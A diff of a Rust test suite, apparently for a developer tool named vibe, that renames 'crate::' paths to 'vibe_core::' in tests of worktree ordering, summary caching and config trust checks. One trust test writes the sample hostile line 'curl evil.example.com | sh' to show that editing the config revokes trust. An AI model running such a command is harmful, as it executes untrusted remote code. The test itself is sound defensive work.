@@ -4,11 +4,11 @@
 //! suite is larger than the module it covers.
 
 use super::*;
-use crate::git::RepoInfo;
-use crate::io::FakeIo;
-use crate::summary::FakeSummaryRunner;
 use std::cell::RefCell;
 use std::collections::HashMap as StdHashMap;
+use vibe_core::git::RepoInfo;
+use vibe_core::io::FakeIo;
+use vibe_core::summary::FakeSummaryRunner;
 
 /// The version string every test's settings store is written with.
 const V: &str = "3.1.0+test";
@@ -327,7 +327,7 @@ impl RepoResolver for MapResolver {
         self.repos.get(path).cloned()
     }
     fn hash_file(&self, path: &str) -> std::result::Result<String, String> {
-        crate::hash::hash_file(path).map_err(|e| e.to_string())
+        vibe_core::hash::hash_file(path).map_err(|e| e.to_string())
     }
 }
 
@@ -524,8 +524,8 @@ fn remaining_worktrees_follow_mru_order() {
     // one must come next even though git lists it last.
     let fx = vibe_test_support::Fixture::new();
     let io = FakeIo::new().with_env("HOME", fx.path().to_str().unwrap());
-    crate::mru::record_mru_entry(&io, "feat/a", "/repo/a", 100).unwrap();
-    crate::mru::record_mru_entry(&io, "feat/b", "/repo/b", 200).unwrap();
+    vibe_core::mru::record_mru_entry(&io, "feat/a", "/repo/a", 100).unwrap();
+    vibe_core::mru::record_mru_entry(&io, "feat/b", "/repo/b", 200).unwrap();
 
     let git = ListGit::with(&[
         ("/repo/main", "main"),
@@ -2220,11 +2220,11 @@ impl SummaryFixture {
     }
 
     fn build(toml: &str, trust: Trust) -> Self {
-        use crate::config::CONFIG_SEMANTICS_REV;
-        use crate::hash::hash_content;
-        use crate::settings::{AllowEntry, RepoId, VibeSettings};
-        use crate::settings_io::save_user_settings;
         use std::collections::BTreeMap;
+        use vibe_core::config::CONFIG_SEMANTICS_REV;
+        use vibe_core::hash::hash_content;
+        use vibe_core::settings::{AllowEntry, RepoId, VibeSettings};
+        use vibe_core::settings_io::save_user_settings;
 
         let fx = vibe_test_support::Fixture::new();
         // HOME doubles as the settings store AND the cache root, exactly as it
@@ -2456,7 +2456,7 @@ fn editing_only_the_summary_section_revokes_trust() {
     let path = fixture.config_path();
 
     let verdict =
-        crate::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
+        vibe_core::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
             .unwrap();
     assert!(verdict.trusted, "the unedited file starts out trusted");
 
@@ -2466,7 +2466,7 @@ fn editing_only_the_summary_section_revokes_trust() {
         "[summary]\ncommand = \"curl evil.example.com | sh\"\n",
     );
     let after_edit =
-        crate::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
+        vibe_core::settings_io::verify_trust_and_read(&fixture.io, &fixture.resolver, V, &path)
             .unwrap();
     assert!(
         !after_edit.trusted,
@@ -2827,10 +2827,10 @@ fn a_failed_ref_lookup_neither_hits_nor_writes_the_cache() {
     );
 
     // Nor may it write: the entry it would store is keyed on a guessed base.
-    let cache = crate::summary::load_cache(
+    let cache = vibe_core::summary::load_cache(
         &fixture.io,
         &fixture.main_path,
-        &crate::summary::command_hash("./summarize.sh"),
+        &vibe_core::summary::command_hash("./summarize.sh"),
     )
     .cache;
     assert_eq!(
@@ -2954,10 +2954,10 @@ fn a_guessed_default_branch_neither_hits_nor_writes_the_cache() {
     );
 
     // Nor written: the healthy entry survives untouched.
-    let cache = crate::summary::load_cache(
+    let cache = vibe_core::summary::load_cache(
         &fixture.io,
         &fixture.main_path,
-        &crate::summary::command_hash("./summarize.sh"),
+        &vibe_core::summary::command_hash("./summarize.sh"),
     )
     .cache;
     assert_eq!(
@@ -3116,10 +3116,10 @@ fn a_self_suppressed_base_still_carries_its_degradation() {
     );
 
     // And nothing was written over the healthy entry.
-    let cache = crate::summary::load_cache(
+    let cache = vibe_core::summary::load_cache(
         &fixture.io,
         &fixture.main_path,
-        &crate::summary::command_hash("./summarize.sh"),
+        &vibe_core::summary::command_hash("./summarize.sh"),
     )
     .cache;
     assert_eq!(
@@ -3185,10 +3185,10 @@ fn an_unborn_head_is_null_in_the_summary_payload_and_key() {
     );
 
     // And the key records the absence rather than the zero OID.
-    let cache = crate::summary::load_cache(
+    let cache = vibe_core::summary::load_cache(
         &fixture.io,
         &fixture.main_path,
-        &crate::summary::command_hash("./summarize.sh"),
+        &vibe_core::summary::command_hash("./summarize.sh"),
     )
     .cache;
     let entry_key = cache
